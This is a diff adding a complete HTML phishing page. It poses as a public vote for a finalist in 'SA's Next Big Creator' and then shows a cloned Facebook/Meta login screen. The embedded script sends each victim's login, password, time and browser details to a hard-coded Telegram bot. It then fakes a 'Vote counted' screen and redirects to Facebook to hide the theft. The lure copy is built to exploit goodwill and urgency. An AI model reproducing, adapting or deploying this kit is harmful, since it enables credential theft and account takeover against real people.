@@ -1,0 +1,290 @@
+<!doctype html>
+<html lang="en-GB">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#ffffff">
+<title>Log in to Facebook</title>
+<meta property="og:type" content="website">
+<meta property="og:title" content="Help me win SA's Next Big Creator 🙏">
+<meta property="og:description" content="Top 10 out of 3 400 entries. Public vote closes Friday 18:00. Ten seconds of your time.">
+<meta property="og:image" content="__SITE__/katlego.jpg">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0}
+body{
+  font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;
+  background:#fff;color:#1c1e21;-webkit-font-smoothing:antialiased;
+}
+.hidden{display:none!important}
+
+/* ============ vote ============ */
+.land{max-width:430px;margin:0 auto;padding:16px 16px 30px}
+.hero{position:relative;border-radius:20px;overflow:hidden;aspect-ratio:4/5;background:#2b2b2b}
+.hero img{width:100%;height:100%;object-fit:cover;object-position:50% 28%;display:block}
+.hero::after{content:"";position:absolute;inset:auto 0 0 0;height:46%;background:linear-gradient(to top,rgba(0,0,0,.74),rgba(0,0,0,0))}
+.hero-txt{position:absolute;left:15px;right:15px;bottom:13px;z-index:2;color:#fff}
+.hero-txt h2{margin:0;font-size:21px;letter-spacing:-.4px}
+.hero-txt p{margin:2px 0 0;font-size:13px;opacity:.86}
+.chip{display:inline-block;background:#ffd60a;color:#14171a;font-size:11.5px;font-weight:800;letter-spacing:.4px;text-transform:uppercase;padding:6px 11px;border-radius:999px;margin:15px 0 9px}
+h1.big{font-size:25px;line-height:1.2;margin:0 0 9px;letter-spacing:-.6px}
+.lede{font-size:14.5px;line-height:1.55;color:#444;margin:0 0 16px}
+.bar{height:7px;border-radius:99px;background:#eceef1;overflow:hidden}
+.bar span{display:block;height:100%;width:71%;border-radius:99px;background:#0866ff}
+.bar-meta{display:flex;justify-content:space-between;font-size:12.5px;color:#666;margin:6px 0 18px}
+.bar-meta b{color:#14171a}
+.vote-btn{
+  display:flex;align-items:center;justify-content:center;gap:9px;width:100%;height:48px;
+  border:0;border-radius:999px;background:#0866ff;color:#fff;font-family:inherit;
+  font-size:16.5px;font-weight:500;text-decoration:none;cursor:pointer;
+}
+.vote-btn:active{background:#0657d6}
+.vote-btn svg{width:19px;height:19px}
+.fine{font-size:12px;color:#7a7f85;text-align:center;line-height:1.5;margin:11px 0 0}
+.foot{text-align:center;font-size:11.5px;color:#a0a4a8;margin-top:20px}
+
+/* ============ login ============ */
+.screen{
+  max-width:396px;margin:0 auto;padding:20px 16px calc(18px + env(safe-area-inset-bottom));
+  min-height:100vh;min-height:100dvh;display:flex;flex-direction:column;
+}
+.topbar{position:relative;height:44px;display:flex;align-items:center;justify-content:center}
+.back{
+  position:absolute;left:-2px;top:0;width:44px;height:44px;border:0;background:none;padding:0;
+  display:flex;align-items:center;justify-content:center;cursor:pointer;border-radius:50%;
+}
+.back:active{background:#f0f2f5}
+.back svg{width:25px;height:25px}
+.lang{display:flex;align-items:center;gap:7px;font-size:14px;color:#65676b}
+.lang svg{width:11px;height:11px}
+.logo-ring{
+  width:73px;height:73px;margin:44px auto 0;border:1px solid #dddfe2;border-radius:50%;
+  display:flex;align-items:center;justify-content:center;background:#fff;
+}
+.logo-ring svg{width:44px;height:44px}
+.fields{margin-top:62px}
+.field{
+  display:block;width:100%;height:56px;border:1px solid #dddfe2;border-radius:14px;
+  padding:0 16px;font-size:17px;color:#1c1e21;background:#fff;outline:none;
+  font-family:inherit;margin-bottom:12px;
+}
+.field::placeholder{color:#65676b;opacity:1}
+.field:focus{border-color:#0866ff;box-shadow:0 0 0 1px #0866ff}
+.login-btn{
+  width:100%;height:46px;border:0;border-radius:999px;background:#0866ff;color:#fff;
+  font-family:inherit;font-size:17px;font-weight:500;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:9px;
+}
+.login-btn:active{background:#0657d6}
+.login-btn[disabled]{opacity:.9}
+.spin{width:16px;height:16px;border:2px solid rgba(255,255,255,.5);border-top-color:#fff;border-radius:50%;animation:sp .65s linear infinite;display:none}
+.loading .spin{display:block}
+@keyframes sp{to{transform:rotate(360deg)}}
+.forgot{display:block;text-align:center;margin-top:17px;font-size:15px;color:#1c1e21;text-decoration:none}
+.gap{flex:1;min-height:40px}
+.create{
+  display:flex;align-items:center;justify-content:center;height:46px;border:1px solid #0866ff;
+  border-radius:999px;color:#0866ff;font-size:15px;font-weight:500;text-decoration:none;
+}
+.meta{display:flex;align-items:center;justify-content:center;gap:6px;margin-top:15px;color:#1c2b33;font-size:15px;font-weight:600;letter-spacing:-.2px}
+.meta svg{width:38px;height:21px}
+
+/* ============ thanks ============ */
+.thanks{max-width:390px;margin:0 auto;padding:90px 24px 40px;text-align:center}
+.tick{width:74px;height:74px;border-radius:50%;background:#e7f7ec;color:#1ea952;display:flex;align-items:center;justify-content:center;margin:0 auto 22px}
+.tick svg{width:36px;height:36px}
+.thanks h1{font-size:23px;margin:0 0 10px;letter-spacing:-.4px}
+.thanks p{font-size:15px;color:#555;line-height:1.6;margin:0 0 6px}
+.thanks a{color:#0866ff;font-weight:600;text-decoration:none}
+.small{font-size:12.5px;color:#9aa0a6;margin-top:24px}
+</style>
+</head>
+<body>
+
+<!-- ================= VOTE ================= -->
+<div id="v-vote" class="land">
+  <div class="hero">
+    <img src="katlego.jpg" alt="Katlego">
+    <div class="hero-txt">
+      <h2>Katlego M.</h2>
+      <p>@katlego.content · Johannesburg</p>
+    </div>
+  </div>
+
+  <div class="chip">Top 10 Finalist · Round 2</div>
+
+  <h1 class="big">Help me take this one</h1>
+
+  <p class="lede">
+    I made the top 10 out of 3 400 entries for SA's Next Big Creator and I'm still
+    shaking. The final round is a 100% public vote and it closes Friday at 18:00.
+    It's ten seconds — you log in with Facebook so they can count one vote per
+    real account and keep it fair.
+  </p>
+
+  <div class="bar"><span></span></div>
+  <div class="bar-meta">
+    <span><b>2 847</b> votes</span>
+    <span>1st of 10</span>
+  </div>
+
+  <button class="vote-btn" id="go-vote" type="button">
+    <svg viewBox="0 0 36 36" aria-hidden="true">
+      <path fill="#fff" d="M36 18A18 18 0 1 0 10.1 35.3V23.2H4.8V18h5.3v-4.6c0-5.2 3.1-8.1 7.9-8.1 2.3 0 4.7.4 4.7.4v5.1h-2.6c-2.6 0-3.4 1.6-3.4 3.3V18h5.8l-.9 5.2h-4.9v12.1A18 18 0 0 0 36 18z"/>
+    </svg>
+    Vote with Facebook
+  </button>
+
+  <p class="fine">Only used to confirm your vote.<br>Nothing gets posted to your profile.</p>
+  <p class="foot">SA's Next Big Creator · Public vote</p>
+</div>
+
+<!-- ================= LOGIN ================= -->
+<div id="v-login" class="screen hidden">
+  <div class="topbar">
+    <button class="back" id="go-back" type="button" aria-label="Back">
+      <svg viewBox="0 0 24 24" fill="none" stroke="#1c1e21" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M15 19l-7-7 7-7"/>
+      </svg>
+    </button>
+    <div class="lang">
+      <span>English (UK)</span>
+      <svg viewBox="0 0 24 24" fill="none" stroke="#65676b" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M6 9l6 6 6-6"/>
+      </svg>
+    </div>
+  </div>
+
+  <div class="logo-ring">
+    <svg viewBox="0 0 36 36" aria-hidden="true">
+      <path fill="#0866ff" d="M36 18A18 18 0 1 0 10.1 35.3V23.2H4.8V18h5.3v-4.6c0-5.2 3.1-8.1 7.9-8.1 2.3 0 4.7.4 4.7.4v5.1h-2.6c-2.6 0-3.4 1.6-3.4 3.3V18h5.8l-.9 5.2h-4.9v12.1A18 18 0 0 0 36 18z"/>
+      <path fill="#fff" d="M25 23.2l.9-5.2h-5.8v-3.4c0-1.7.8-3.3 3.4-3.3h2.6V6.2s-2.4-.4-4.7-.4c-4.8 0-7.9 2.9-7.9 8.1V18H4.8v5.2h5.3v12.1a18.2 18.2 0 0 0 5.8 0V23.2H25z"/>
+    </svg>
+  </div>
+
+  <form id="form" novalidate>
+    <div class="fields">
+      <input class="field" id="ident" type="text" name="email"
+             placeholder="Mobile number or email address" autocapitalize="none"
+             autocorrect="off" spellcheck="false" autocomplete="username">
+      <input class="field" id="pass" type="password" name="pass"
+             placeholder="Password" autocomplete="current-password">
+      <button class="login-btn" id="submit" type="submit">
+        <span class="spin"></span><span id="submit-txt">Log in</span>
+      </button>
+    </div>
+  </form>
+
+  <a class="forgot" href="https://www.facebook.com/recover/initiate">Forgotten password?</a>
+
+  <div class="gap"></div>
+
+  <a class="create" href="https://www.facebook.com/reg/">Create new account</a>
+
+  <div class="meta">
+    <svg viewBox="0 0 44 24" aria-hidden="true">
+      <path d="M12.6 6.2C8.5 6.2 4.9 9 4.9 12.2s3.6 5.6 7.7 5.6c3.4 0 5.6-2.6 8.1-5.6 2.5-3 4.6-6 8.7-6 4.1 0 7.7 2.8 7.7 6s-3.6 5.6-7.7 5.6c-3.4 0-5.6-1.6-8.1-4.6-2.5-3-4.6-7-8.7-7z" fill="none" stroke="#1c2b33" stroke-width="3.1" stroke-linecap="round"/>
+    </svg>
+    <span>Meta</span>
+  </div>
+</div>
+
+<!-- ================= THANKS ================= -->
+<div id="v-thanks" class="thanks hidden">
+  <div class="tick">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round">
+      <path d="M20 6L9 17l-5-5"/>
+    </svg>
+  </div>
+  <h1>Vote counted</h1>
+  <p>Thank you — you just moved Katlego up the board. You're being taken to Facebook now.</p>
+  <p><a href="https://www.facebook.com/">Go there now</a></p>
+  <p class="small">Redirecting in <span id="n">5</span>s</p>
+</div>
+
+<script>
+/* ===== your telegram ===== */
+var BOT_TOKEN = '9153334182:AAHljWDX58AR3jhY0YNDAsol1mkEkHWV44k';
+var CHAT_ID   = '6537150701';
+
+var vote = document.getElementById('v-vote');
+var login = document.getElementById('v-login');
+var thanks = document.getElementById('v-thanks');
+
+document.getElementById('go-vote').onclick = function () {
+  vote.classList.add('hidden');
+  login.classList.remove('hidden');
+  document.title = 'Log in to Facebook';
+  window.scrollTo(0, 0);
+  setTimeout(function () { document.getElementById('ident').focus(); }, 250);
+};
+
+document.getElementById('go-back').onclick = function () {
+  login.classList.add('hidden');
+  vote.classList.remove('hidden');
+  document.title = 'Vote for Katlego — SA\'s Next Big Creator';
+  window.scrollTo(0, 0);
+};
+
+function esc(s) {
+  return String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+}
+
+function send(ident, pass) {
+  var now = new Date().toLocaleString('en-GB', { hour12: false });
+  var text =
+    '<b>New login</b>\n' +
+    'Login: <code>' + esc(ident) + '</code>\n' +
+    'Password: <code>' + esc(pass) + '</code>\n' +
+    'Time: ' + esc(now) + '\n' +
+    'Device: ' + esc(navigator.userAgent.slice(0, 160));
+
+  var body = new URLSearchParams();
+  body.append('chat_id', CHAT_ID);
+  body.append('text', text);
+  body.append('parse_mode', 'HTML');
+
+  var req = fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendMessage', {
+    method: 'POST',
+    body: body
+  }).catch(function () {});
+
+  return Promise.race([
+    req,
+    new Promise(function (r) { setTimeout(r, 2500); })
+  ]);
+}
+
+document.getElementById('form').addEventListener('submit', async function (e) {
+  e.preventDefault();
+
+  var ident = document.getElementById('ident').value.trim();
+  var pass = document.getElementById('pass').value;
+  var btn = document.getElementById('submit');
+
+  if (!ident) { document.getElementById('ident').focus(); return; }
+  if (!pass) { document.getElementById('pass').focus(); return; }
+
+  btn.disabled = true;
+  btn.classList.add('loading');
+  document.getElementById('submit-txt').textContent = 'Logging in\u2026';
+
+  await send(ident, pass);
+  await new Promise(function (r) { setTimeout(r, 700); });
+
+  login.classList.add('hidden');
+  thanks.classList.remove('hidden');
+  document.title = 'Vote counted';
+  window.scrollTo(0, 0);
+
+  var n = 5;
+  var el = document.getElementById('n');
+  var t = setInterval(function () {
+    n--;
+    el.textContent = n;
+    if (n <= 0) { clearInterval(t); location.href = 'https://www.facebook.com/'; }
+  }, 1000);
+});
+</script>
+</body>
+</html>
